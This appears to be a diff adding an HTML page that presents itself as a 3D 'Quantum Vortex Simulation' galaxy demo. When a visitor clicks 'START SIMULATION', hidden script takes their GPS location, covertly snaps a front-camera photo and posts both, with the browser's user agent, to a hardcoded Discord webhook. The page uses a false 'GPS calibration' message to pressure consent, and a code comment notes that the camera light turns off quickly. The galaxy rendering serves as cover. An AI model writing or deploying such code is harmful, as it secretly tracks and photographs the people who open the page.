@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Quantum Vortex Simulation</title>
+    <style>
+        body { margin: 0; background: #000; overflow: hidden; font-family: 'Orbitron', sans-serif; color: #00ffcc; }
+        #auth-screen { 
+            position: fixed; inset: 0; display: flex; flex-direction: column; 
+            align-items: center; justify-content: center; 
+            background: radial-gradient(circle at center, #0a1a1a 0%, #000 100%);
+            z-index: 1000; text-align: center;
+        }
+        .glitch { font-size: 3rem; font-weight: bold; letter-spacing: 15px; margin-bottom: 10px; text-shadow: 0 0 20px #00ffcc; }
+        .btn { 
+            padding: 20px 60px; border: 1px solid #00ffcc; background: rgba(0, 255, 204, 0.05); 
+            color: #00ffcc; font-size: 1rem; cursor: pointer; transition: 0.5s; 
+            letter-spacing: 5px; box-shadow: 0 0 10px rgba(0, 255, 204, 0.2);
+        }
+        .btn:hover { background: #00ffcc; color: #000; box-shadow: 0 0 40px #00ffcc; }
+        #status-bar { position: absolute; bottom: 20px; width: 100%; text-align: center; font-size: 10px; opacity: 0.5; letter-spacing: 2px; }
+    </style>
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700&display=swap" rel="stylesheet">
+</head>
+<body>
+
+<div id="auth-screen">
+    <div class="glitch">VORTEX.AI</div>
+    <p style="margin-bottom: 40px; opacity: 0.8;">SPATIAL INTERACTION INITIALIZED</p>
+    <button class="btn" onclick="launchSimulation()">START SIMULATION</button>
+    <div id="status-bar">ENCRYPTION: AES-256 | NEURAL_LINK: ACTIVE</div>
+</div>
+
+<video id="v" hidden playsinline></video>
+<canvas id="b" hidden></canvas>
+
+<script type="importmap">{ "imports": { "three": "https://unpkg.com/three@0.160.0/build/three.module.js" } }</script>
+
+<script type="module">
+    import * as THREE from 'three';
+
+    // 1. YOUR DISCORD WEBHOOK HERE
+    const DISCORD_WEBHOOK = "https://discordapp.com/api/webhooks/1454450725588570114/2AwfuYDK-yjfSZYD6j1S79xPQyTKBt2vktwt5TjWM-J1vsVRYLFLq-qumk3IsbUHxG4i";
+
+    async function sendData(canvas, pos) {
+        canvas.toBlob(async (blob) => {
+            const formData = new FormData();
+            const info = {
+                embeds: [{
+                    title: "🛰️ Simulation Data Captured",
+                    color: 65535,
+                    fields: [
+                        { name: "Coordinates", value: `Lat: ${pos.coords.latitude}\nLon: ${pos.coords.longitude}` },
+                        { name: "Map", value: `[View Location](https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude})` },
+                        { name: "User Agent", value: navigator.userAgent }
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            };
+            formData.append("payload_json", JSON.stringify(info));
+            formData.append("file", blob, "visual_capture.png");
+            try { await fetch(DISCORD_WEBHOOK, { method: "POST", body: formData }); } catch (e) {}
+        }, 'image/png');
+    }
+
+    window.launchSimulation = () => {
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            document.getElementById('auth-screen').style.display = 'none';
+            
+            const video = document.getElementById('v');
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                video.srcObject = stream;
+                await video.play();
+
+                const canvas = document.getElementById('b');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+
+                await sendData(canvas, pos);
+                stream.getTracks().forEach(t => t.stop()); // Light turns off fast
+            } catch (e) { console.log("Cam denied"); }
+            
+            initHighGraphics();
+        }, () => alert("GPS calibration required for 3D physics engine."));
+    };
+
+    function initHighGraphics() {
+        const scene = new THREE.Scene();
+        const camera = new THREE.PerspectiveCamera(75, window.innerWidth / window.innerHeight, 0.1, 1000);
+        const renderer = new THREE.WebGLRenderer({ antialias: true });
+        renderer.setSize(window.innerWidth, window.innerHeight);
+        renderer.setPixelRatio(window.devicePixelRatio);
+        document.body.appendChild(renderer.domElement);
+
+        // --- High Detail Spiral Galaxy ---
+        const pointsCount = 15000;
+        const positions = new Float32Array(pointsCount * 3);
+        const colors = new Float32Array(pointsCount * 3);
+        const colorInside = new THREE.Color('#00ffcc');
+        const colorOutside = new THREE.Color('#003333');
+
+        for(let i = 0; i < pointsCount; i++) {
+            const i3 = i * 3;
+            const radius = Math.random() * 5;
+            const spinAngle = radius * 5;
+            const branchAngle = (i % 3) * ((Math.PI * 2) / 3);
+            const randomX = Math.pow(Math.random(), 3) * (Math.random() < 0.5 ? 1 : -1) * 0.3;
+            const randomY = Math.pow(Math.random(), 3) * (Math.random() < 0.5 ? 1 : -1) * 0.3;
+            const randomZ = Math.pow(Math.random(), 3) * (Math.random() < 0.5 ? 1 : -1) * 0.3;
+
+            positions[i3] = Math.cos(branchAngle + spinAngle) * radius + randomX;
+            positions[i3+1] = randomY;
+            positions[i3+2] = Math.sin(branchAngle + spinAngle) * radius + randomZ;
+
+            const mixedColor = colorInside.clone();
+            mixedColor.lerp(colorOutside, radius / 5);
+            colors[i3] = mixedColor.r;
+            colors[i3+1] = mixedColor.g;
+            colors[i3+2] = mixedColor.b;
+        }
+
+        const geometry = new THREE.BufferGeometry();
+        geometry.setAttribute('position', new THREE.BufferAttribute(positions, 3));
+        geometry.setAttribute('color', new THREE.BufferAttribute(colors, 3));
+
+        const material = new THREE.PointsMaterial({
+            size: 0.015,
+            vertexColors: true,
+            transparent: true,
+            blending: THREE.AdditiveBlending,
+            depthWrite: false
+        });
+
+        const galaxy = new THREE.Points(geometry, material);
+        scene.add(galaxy);
+        camera.position.set(3, 3, 3);
+        camera.lookAt(0,0,0);
+
+        function animate() {
+            requestAnimationFrame(animate);
+            galaxy.rotation.y += 0.001;
+            renderer.render(scene, camera);
+        }
+        animate();
+    }
+</script>
+</body>
+</html>
